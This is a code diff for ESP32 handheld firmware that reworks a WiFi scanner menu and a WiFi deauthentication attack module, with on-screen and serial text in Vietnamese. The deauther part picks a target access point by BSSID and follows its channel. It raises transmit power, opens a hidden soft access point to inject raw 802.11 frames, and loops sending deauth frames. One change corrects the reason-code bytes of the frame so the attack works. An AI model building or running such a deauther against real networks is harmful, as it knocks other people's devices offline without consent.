@@ -22,50 +22,56 @@ unsigned long itemSelectTime = 0;
 void wifiscanSetup() {
   Serial.begin(115200);
   u8g2.setFont(u8g2_font_6x10_tr);
-  
-  WiFi.mode(WIFI_STA);
-  WiFi.disconnect();
-  
+
+  if (BLEDevice::getInitialized()) {
+    BLEDevice::getAdvertising()->stop();
+    BLEDevice::getScan()->stop();
+  }
+
+  currentIndex = 0;
+  listStartIndex = 0;
+  isDetailView = false;
+  isScanComplete = false;
+
   pinMode(BUTTON_UP_PIN, INPUT_PULLUP);
   pinMode(BUTTON_DOWN_PIN, INPUT_PULLUP);
   pinMode(BTN_PIN_RIGHT, INPUT_PULLUP);
   pinMode(BTN_PIN_LEFT, INPUT_PULLUP);
-  
-  for (int cycle = 0; cycle < 3; cycle++) { 
-    for (int i = 0; i < 3; i++) {
-      u8g2.clearBuffer();
-      u8g2.setFont(u8g2_font_6x10_tr);
-      u8g2.drawStr(0, 10, "Dang quet WiFi");
 
-      String dots = "";
-      for (int j = 0; j <= i; j++) {
-        dots += ".";
-        setNeoPixelColour("white");
-      }
-      setNeoPixelColour("0");
-      
-      u8g2.drawStr(86, 10, dots.c_str()); 
+  u8g2.clearBuffer();
+  u8g2.drawStr(0, 15, "Dang quet WiFi...");
+  u8g2.sendBuffer();
+  setNeoPixelColour("white");
 
-      u8g2.sendBuffer();
-      delay(300); 
-    }
-  }
-  
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  WiFi.scanDelete();
+  WiFi.scanNetworks(true); // Quet bat dong bo, khong chan nut OK
+
   scan_StartTime = millis();
   itemSelectTime = millis();
-  isScanComplete = false;
 }
 
 void wifiscanLoop() {
   unsigned long currentMillis = millis();
 
-  if (!isScanComplete && currentMillis - scan_StartTime < scanTimeout) {
-    int foundNetworks = WiFi.scanNetworks();
+  if (!isScanComplete) {
+    int foundNetworks = WiFi.scanComplete();
     if (foundNetworks >= 0) {
       isScanComplete = true;
-      itemSelectTime = millis();
+      setNeoPixelColour("0");
+      itemSelectTime = currentMillis;
+    } else if (currentMillis - scan_StartTime >= 10000) {
+      isScanComplete = true;
+      setNeoPixelColour("0");
+      itemSelectTime = currentMillis;
+    } else {
+      return;
     }
   }
+
+  int networkCount = WiFi.scanComplete();
+  if (networkCount < 0) networkCount = 0;
 
   if (currentMillis - lastButtonPress > debounceTime) {
     if (digitalRead(BUTTON_UP_PIN) == LOW) {
@@ -78,7 +84,7 @@ void wifiscanLoop() {
       }
       lastButtonPress = currentMillis;
     } else if (digitalRead(BUTTON_DOWN_PIN) == LOW) {
-      if (currentIndex < WiFi.scanComplete() - 1) {
+      if (currentIndex < networkCount - 1) {
         currentIndex++;
         if (currentIndex >= listStartIndex + 5) {
           listStartIndex++;
@@ -87,9 +93,15 @@ void wifiscanLoop() {
       }
       lastButtonPress = currentMillis;
     } else if (digitalRead(BTN_PIN_RIGHT) == LOW) {
-      isDetailView = true;
-      itemSelectTime = currentMillis;
+      if (networkCount > 0) {
+        isDetailView = true;
+        itemSelectTime = currentMillis;
+      }
       lastButtonPress = currentMillis;
+    } else if (!isDetailView && digitalRead(BTN_PIN_LEFT) == LOW) {
+      lastButtonPress = currentMillis;
+      wifiscanSetup();
+      return;
     }
   }
 
@@ -98,25 +110,28 @@ void wifiscanLoop() {
     u8g2.setFont(u8g2_font_5x8_tr);
     u8g2.drawStr(0, 10, "Mang Wi-Fi:");
 
-    int networkCount = WiFi.scanComplete();
-    for (int i = 0; i < 5; i++) {
-      int currentNetworkIndex = i + listStartIndex;
-      if (currentNetworkIndex >= networkCount) break;
+    if (networkCount == 0) {
+      u8g2.drawStr(0, 30, "Khong tim thay mang.");
+    } else {
+      for (int i = 0; i < 5; i++) {
+        int currentNetworkIndex = i + listStartIndex;
+        if (currentNetworkIndex >= networkCount) break;
 
-      String networkName = WiFi.SSID(currentNetworkIndex);
-      int rssi = WiFi.RSSI(currentNetworkIndex);
+        String networkName = WiFi.SSID(currentNetworkIndex);
+        int rssi = WiFi.RSSI(currentNetworkIndex);
 
-      String networkInfo = networkName.substring(0, 7);
-      String networkrssi = " | RSSI " + String(rssi);
-      u8g2.setFont(u8g2_font_6x10_tr);
+        String networkInfo = networkName.substring(0, 7);
+        String networkrssi = " | RSSI " + String(rssi);
+        u8g2.setFont(u8g2_font_6x10_tr);
 
-      if (currentNetworkIndex == currentIndex) {
-        u8g2.drawStr(0, 23 + i * 10, ">");
-        drawMarqueeStr(10, 23 + i * 10, 40, 10, networkName.c_str(), itemSelectTime);
-      } else {
-        u8g2.drawStr(10, 23 + i * 10, networkInfo.c_str());
+        if (currentNetworkIndex == currentIndex) {
+          u8g2.drawStr(0, 23 + i * 10, ">");
+          drawMarqueeStr(10, 23 + i * 10, 40, 10, networkName.c_str(), itemSelectTime);
+        } else {
+          u8g2.drawStr(10, 23 + i * 10, networkInfo.c_str());
+        }
+        u8g2.drawStr(50, 23 + i * 10, networkrssi.c_str());
       }
-      u8g2.drawStr(50, 23 + i * 10, networkrssi.c_str());
     }
     u8g2.sendBuffer();
   }
@@ -144,7 +159,7 @@ void wifiscanLoop() {
     drawMarqueeStr(0, 60, 128, 8, "Nhan phim TRAI de tro lai", itemSelectTime);
     u8g2.sendBuffer();
 
-    if (digitalRead(BTN_PIN_LEFT) == LOW) {
+    if (digitalRead(BTN_PIN_LEFT) == LOW && (currentMillis - lastButtonPress > debounceTime)) {
       isDetailView = false;
       itemSelectTime = currentMillis;
       lastButtonPress = currentMillis;
@@ -214,7 +229,8 @@ void wsl_bypasser_send_deauth_frame(const wifi_ap_record_t *ap_record, uint8_t c
     memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
     memcpy(&deauth_frame[10], ap_record->bssid, 6); 
     memcpy(&deauth_frame[16], ap_record->bssid, 6); 
-    deauth_frame[26] = 7;
+    deauth_frame[24] = 7;
+    deauth_frame[25] = 0;
     wsl_bypasser_send_raw_frame(deauth_frame, sizeof(deauth_frame));
 }
 
@@ -230,23 +246,9 @@ void drawScanScreen() {
     u8g2.drawStr(0, 10, "Mang Wi-Fi:");
     
     if (scanning) {
-
-    u8g2.setFont(u8g2_font_6x10_tr);
-    for (int cycle = 0; cycle < 3; cycle++) {
-        for (int i = 0; i < 3; i++) {
-            u8g2.clearBuffer();
-            u8g2.drawStr(0, 10, "Dang quet WiFi");
-            String dots = "";
-            for (int j = 0; j <= i; j++) {
-                dots += ".";
-            }
-            u8g2.setFont(u8g2_font_6x10_tr);
-            u8g2.drawStr(86, 10, dots.c_str());
-            setNeoPixelColour("white");
-            u8g2.sendBuffer();
-            delay(300);
-        }
-    }
+        u8g2.clearBuffer();
+        u8g2.setFont(u8g2_font_6x10_tr);
+        u8g2.drawStr(0, 15, "Dang quet WiFi...");
         if (lastNeoPixelColour != "white") {
             setNeoPixelColour("white");
             lastNeoPixelColour = "white";
@@ -291,31 +293,37 @@ bool scanNetworks() {
     currentIndex = 0;
     listStartIndex = 0;
     drawScanScreen();
-    WiFi.mode(WIFI_STA);
+    WiFi.mode(WIFI_AP_STA);
     WiFi.disconnect();
-    delay(1);
+    WiFi.scanDelete();
+    delay(20);
 
     network_count = WiFi.scanNetworks();
-    if (network_count == 0) {
+    if (network_count <= 0) {
+        network_count = 0;
         scanning = false;
         drawScanScreen();
         isScanComplete = true;
         return false;
     }
 
-    if (ap_list) free(ap_list);
+    if (ap_list) {
+        free(ap_list);
+        ap_list = nullptr;
+    }
     ap_list = (wifi_ap_record_t *)malloc(network_count * sizeof(wifi_ap_record_t));
     if (!ap_list) {
+        network_count = 0;
         scanning = false;
         drawScanScreen();
-        isScanComplete = false;
+        isScanComplete = true;
         return false;
     }
 
     for (int i = 0; i < network_count; i++) {
         wifi_ap_record_t ap_record = {};
         memcpy(ap_record.bssid, WiFi.BSSID(i), 6);
-        strncpy((char*)ap_record.ssid, WiFi.SSID(i).c_str(), sizeof(ap_record.ssid));
+        strncpy((char*)ap_record.ssid, WiFi.SSID(i).c_str(), sizeof(ap_record.ssid) - 1);
         ap_record.rssi = WiFi.RSSI(i);
         ap_record.primary = WiFi.channel(i);
         ap_record.authmode = WiFi.encryptionType(i);
@@ -330,32 +338,20 @@ bool scanNetworks() {
 }
 
 bool checkApChannel(const uint8_t *bssid, uint8_t *channel) {
-    WiFi.mode(WIFI_STA);
-    WiFi.disconnect();
-    delay(100);
-
     int n = WiFi.scanNetworks();
     for (int i = 0; i < n; i++) {
         if (memcmp(WiFi.BSSID(i), bssid, 6) == 0) {
             *channel = WiFi.channel(i);
-            WiFi.mode(WIFI_AP);
-            delay(100);
             return true;
         }
     }
-
-    WiFi.mode(WIFI_AP);
-    delay(100);
     return false;
 }
 
 void resetWifi() {
-    esp_wifi_stop();
-    delay(200);
-    esp_wifi_start();
-    delay(200);
-    packet_count = 0;
-    success_count = 0;
+    WiFi.mode(WIFI_AP_STA);
+    WiFi.softAP("nRF-BOX", "deauth123", selectedChannel, 1);
+    esp_wifi_set_ps(WIFI_PS_NONE);
     consecutive_failures = 0;
 }
 
@@ -396,33 +392,32 @@ void drawAttackScreen(bool fullRedraw = true) {
 void handleButtons() {
     unsigned long currentMillis = millis();
 
-    if (digitalRead(BTN_PIN_RIGHT) == LOW && currentMillis - lastRightButtonPress >= rightDebounceTime && !scanning) {
-        unsigned long start = micros(); 
+    if (digitalRead(BTN_PIN_RIGHT) == LOW && currentMillis - lastRightButtonPress >= debounceTime && !scanning) {
         lastRightButtonPress = currentMillis;
-
-        delayMicroseconds(400);
-        if (digitalRead(BTN_PIN_RIGHT) != LOW) return;
 
         if (!isDetailView && network_count > 0) {
             isDetailView = true;
             selectedAp = ap_list[currentIndex];
             selectedChannel = ap_list[currentIndex].primary;
+            packet_count = 0;
+            success_count = 0;
+            consecutive_failures = 0;
+            attack_running = false;
             itemSelectTime = currentMillis;
             drawAttackScreen();
         } else if (isDetailView) {
-            bool prev_running = attack_running;
-            attack_running = !attack_running; 
+            attack_running = !attack_running;
             if (!attack_running) {
                 last_packet_time = 0;
-                esp_wifi_stop(); 
-            } else if (!prev_running) {
-                esp_wifi_start(); 
+            } else {
+                consecutive_failures = 0;
+                WiFi.softAP("nRF-BOX", "deauth123", selectedChannel, 1);
+                esp_wifi_set_channel(selectedChannel, WIFI_SECOND_CHAN_NONE);
             }
             Serial.print("Nhan phim PHAI, tan cong: "); Serial.println(attack_running ? "Dang chay" : "Da dung");
-            drawAttackScreen(false); 
+            drawAttackScreen(false);
         }
-        while (digitalRead(BTN_PIN_RIGHT) == LOW); 
-        Serial.print("Chuyen do tre: "); Serial.println(micros() - start); 
+        return;
     }
 
     if (currentMillis - lastButtonPress < debounceTime || scanning) return;
@@ -437,7 +432,6 @@ void handleButtons() {
             drawScanScreen();
         }
         lastButtonPress = currentMillis;
-        while (digitalRead(BUTTON_UP_PIN) == LOW); 
     } else if (digitalRead(BUTTON_DOWN_PIN) == LOW) {
         if (!isDetailView && currentIndex < network_count - 1) {
             currentIndex++;
@@ -448,60 +442,48 @@ void handleButtons() {
             drawScanScreen();
         }
         lastButtonPress = currentMillis;
-        while (digitalRead(BUTTON_DOWN_PIN) == LOW); 
     } else if (digitalRead(BTN_PIN_LEFT) == LOW) {
-        if (isDetailView) { 
+        if (isDetailView) {
             attack_running = false;
             last_packet_time = 0;
-            esp_wifi_stop(); 
             isDetailView = false;
             itemSelectTime = currentMillis;
             drawScanScreen();
         }
         lastButtonPress = currentMillis;
-        while (digitalRead(BTN_PIN_LEFT) == LOW); 
     }
 }
 
 void deautherSetup() {
     Serial.begin(115200);
-    u8g2.begin();
+
+    if (BLEDevice::getInitialized()) {
+        BLEDevice::getAdvertising()->stop();
+        BLEDevice::getScan()->stop();
+    }
 
     pinMode(BUTTON_UP_PIN, INPUT_PULLUP);
     pinMode(BUTTON_DOWN_PIN, INPUT_PULLUP);
     pinMode(BTN_PIN_RIGHT, INPUT_PULLUP);
     pinMode(BTN_PIN_LEFT, INPUT_PULLUP);
 
+    currentIndex = 0;
+    listStartIndex = 0;
+    isDetailView = false;
+    attack_running = false;
+    packet_count = 0;
+    success_count = 0;
+    consecutive_failures = 0;
+    last_packet_time = 0;
+
     setNeoPixelColour("0");
     lastNeoPixelColour = "0";
 
-    WiFi.mode(WIFI_STA);
+    WiFi.mode(WIFI_AP_STA);
     WiFi.disconnect();
-
-    esp_err_t ret = nvs_flash_init();
-    if (ret == ESP_ERR_NVS_NO_FREE_PAGES || ret == ESP_ERR_NVS_NEW_VERSION_FOUND) {
-        ESP_ERROR_CHECK(nvs_flash_erase());
-        ret = nvs_flash_init();
-    }
-    ESP_ERROR_CHECK(ret);
-
-    wifi_init_config_t cfg = WIFI_INIT_CONFIG_DEFAULT();
-    ESP_ERROR_CHECK(esp_wifi_init(&cfg));
-    ESP_ERROR_CHECK(esp_wifi_set_storage(WIFI_STORAGE_RAM));
-    ESP_ERROR_CHECK(esp_wifi_set_mode(WIFI_MODE_AP));
-    ESP_ERROR_CHECK(esp_wifi_start());
-    ESP_ERROR_CHECK(esp_wifi_set_max_tx_power(82));
-    ESP_ERROR_CHECK(esp_wifi_set_ps(WIFI_PS_NONE));
-
-    wifi_config_t ap_config = {};
-    strncpy((char*)ap_config.ap.ssid, "ESP32DIV", sizeof(ap_config.ap.ssid));
-    ap_config.ap.ssid_len = strlen("ESP32DIV");
-    strncpy((char*)ap_config.ap.password, "deauth123", sizeof(ap_config.ap.password));
-    ap_config.ap.authmode = WIFI_AUTH_WPA2_PSK;
-    ap_config.ap.ssid_hidden = 0;
-    ap_config.ap.max_connection = 4;
-    ap_config.ap.beacon_interval = 100;
-    ESP_ERROR_CHECK(esp_wifi_set_config(WIFI_IF_AP, &ap_config));
+    WiFi.softAP("nRF-BOX", "deauth123", 1, 1); // AP an de truyen raw 802.11 frame
+    esp_wifi_set_max_tx_power(78);
+    esp_wifi_set_ps(WIFI_PS_NONE);
 
     scan_StartTime = millis();
     isScanComplete = false;
@@ -509,7 +491,7 @@ void deautherSetup() {
 }
 
 void deautherLoop() {
-    handleButtons(); 
+    handleButtons();
 
     unsigned long currentMillis = millis();
     if (!isScanComplete && currentMillis - scan_StartTime < scanTimeout) {
@@ -521,19 +503,16 @@ void deautherLoop() {
 
     if (attack_running && isDetailView) {
         uint32_t heap = ESP.getFreeHeap();
-        if (heap < 80000) {
+        if (heap < 40000) {
             attack_running = false;
             last_packet_time = 0;
-            esp_wifi_stop();
             drawAttackScreen();
-            delay(3000);
             return;
         }
 
-        if (consecutive_failures > 10) {
+        if (consecutive_failures > 15) {
             resetWifi();
             drawAttackScreen();
-            delay(3000);
             return;
         }
 
@@ -549,16 +528,7 @@ void deautherLoop() {
         if (checkApChannel(selectedAp.bssid, &new_channel)) {
             if (new_channel != selectedChannel) {
                 selectedChannel = new_channel;
-                wifi_config_t ap_config = {};
-                strncpy((char*)ap_config.ap.ssid, "nRF-BOX", sizeof(ap_config.ap.ssid));
-                ap_config.ap.ssid_len = strlen("nRF-BOX");
-                strncpy((char*)ap_config.ap.password, "deauth123", sizeof(ap_config.ap.password));
-                ap_config.ap.authmode = WIFI_AUTH_WPA2_PSK;
-                ap_config.ap.ssid_hidden = 0;
-                ap_config.ap.max_connection = 4;
-                ap_config.ap.beacon_interval = 100;
-                ap_config.ap.channel = selectedChannel;
-                ESP_ERROR_CHECK(esp_wifi_set_config(WIFI_IF_AP, &ap_config));
+                WiFi.softAP("nRF-BOX", "deauth123", selectedChannel, 1);
             }
         }
         last_channel_check = currentMillis;
